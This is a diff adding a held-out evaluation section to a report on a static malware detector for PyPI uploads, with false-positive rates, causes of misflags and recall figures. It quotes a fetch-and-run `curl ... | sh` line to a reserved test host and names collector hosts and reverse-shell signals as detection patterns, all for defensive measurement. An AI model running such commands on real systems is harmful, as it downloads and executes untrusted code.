@@ -422,3 +422,60 @@ obfuscator marker, or an archive API next to a credential path. Scanned: one new
 project family (a vendored CPython stdlib, zipimport) flagged; the rule was
 tightened (blob must be carried in the code, chains are scope-aware) and it no
 longer is. **0 new strong projects.** Same caveat: built on these misses.
+
+## Held-out live run (Dec 16, 2026)
+
+Every rule so far was tuned on the Datadog corpus and the October PyPI week, so
+neither measures how the detector behaves on code it has never seen. This run
+does: every PyPI release uploaded in the 24 hours before Dec 16 (backfill from
+the PyPI changelog, 3,015 releases), plus three hours collected live as uploads
+happened. Static parsing only; nothing was installed or run.
+
+**Data.** 2,881 backfill releases downloaded (2,288 projects; 2,830 contain
+Python, 45 timed out or failed to parse, `litellm` among them). 13 were already
+removed as malware before download (`port-thread`, `pyhrev99`-`pyhrev102`, all
+in OSV's malicious-packages list), so the backfill holds no known malware.
+Cross-checking every downloaded name against OSV finds `litellm` and `plural`,
+but OSV lists other versions (1.82.7/1.82.8/1.107.0 and 0.0.1) than the ones we got
+(1.108.32 and 0.44.0). The live collector got 134 releases, none in OSV.
+
+**False-positive rate (strong verdicts, i.e. "malicious").**
+
+| | releases | projects |
+|---|---|---|
+| v4 | 49 (1.73%) | 34 (1.49%) |
+| v5.3 (as deployed) | 23 (0.81%) | 18 (0.79%) |
+| v5.3 + this pass | 9 (0.32%) | 8 (0.35%) |
+
+Live-collected releases: v4 2 strong, v5.3 + this pass 0.
+
+**What the 18 v5.3 flags were, and what changed.**
+
+- *Fixed (10 projects):* `os.dup2(log.fileno(), 1)` read as a reverse shell
+  (the descriptor must now come from a socket); `[cli] + args` and
+  `[*command, wheel]` read as a downloaded script in the script slot (appended
+  lists are spliced, flags are skipped); `session.get("model")` read as an HTTP
+  GET (a requests session takes a URL, not a bare key); a guardrail's blocklist
+  of service names (`"webhook.site"` among 15 others) read as a collector
+  beacon; test fixtures and scanner rules running `curl http://example.invalid/...
+  | sh` (RFC 2606 hosts never resolve to an attacker); `os.environ` reaching
+  an LLM or HTTP helper only through a function parameter (now a weak signal,
+  `exfil_env_via_param`).
+- *True behavior, benign intent (3):* a CLI that pipes a GitHub-hosted install
+  script to bash, one that downloads a PowerShell installer and runs it with
+  `-Command`, a device-registration call that sends the hostname and machine id
+  to the vendor. These do exactly what droppers and beacons do; the verdict is
+  "this code downloads and runs a script" and a human decides whether the host
+  is trusted.
+- *Residual imprecision (5):* a version string from PyPI's JSON API ending up in
+  an install command, flow-insensitive taint where one variable name holds
+  network data in one branch and a command argument in another, and a detached
+  background launcher misread as a shell download.
+
+**Recall held.** Datadog strong stays at 1,772 / 2,406 (73.6%), 0 lost. The one
+rule that can add findings (splicing `*name` lists) was checked on the 1,571
+PyPI-week projects with a `[*name, ...]` literal near a process call: no new
+strong projects. 7 new regression samples (4 benign, 3 malicious) cover these
+shapes. Same caveat as before, now smaller: the fixes were made after looking
+at this day's flags, so the 0.35% is a tuned number on this day; the 0.79% for
+v5.3 is the honest held-out one.
